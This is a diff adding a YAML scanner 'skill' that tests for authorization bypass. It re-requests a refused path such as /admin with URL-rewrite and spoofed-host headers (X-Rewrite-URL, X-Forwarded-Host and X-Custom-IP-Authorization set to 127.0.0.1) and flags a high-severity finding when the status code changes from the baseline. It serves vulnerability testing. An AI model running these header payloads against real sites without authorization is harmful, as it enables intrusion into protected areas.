@@ -1,0 +1,72 @@
+# A skill that runs: auth-bypass-url-headers, produced by the skill compiler.
+#
+# X-Rewrite-URL carries the refused path itself, which is the header IIS rewrite rules read. A bypass is raised only from a recorded comparison, and the finding quotes both exchanges.
+name: auth-bypass-url-headers
+version: 1
+domain: web
+description: Take a path the server refuses and ask for it again with each url-rewrite header a proxy
+  layer reads. Compare each answer with the baseline.
+inputs:
+- name: target
+  kind: url
+  required: true
+  help: the site root, for example https://host
+- name: path
+  kind: path
+  required: false
+  default: ''
+  help: the path the server refuses, for example /admin
+steps:
+- id: baseline
+  tool: http
+  args:
+    url: '{target}{path}'
+- id: x-rewrite-url
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Rewrite-URL: '{target}{path}'
+- id: x-forwarded-host
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Forwarded-Host: 127.0.0.1
+- id: x-host
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Host: 127.0.0.1
+- id: x-custom-ip
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Custom-IP-Authorization: 127.0.0.1
+- id: x-forwarded-server
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Forwarded-Server: 127.0.0.1
+- id: x-original-host
+  tool: http
+  args:
+    url: '{target}{path}'
+    headers:
+      X-Original-Host: 127.0.0.1
+proof:
+  kind: records
+  record_kind: http
+  min: 2
+allowed_tools:
+- http
+rule:
+  kind: status_bypass
+  baseline: baseline
+  check_id: web-auth-bypass-url-headers
+  severity: high
+notes: X-Rewrite-URL carries the refused path itself, which is the header IIS rewrite rules read. A bypass
+  is raised only from a recorded comparison, and the finding quotes both exchanges.
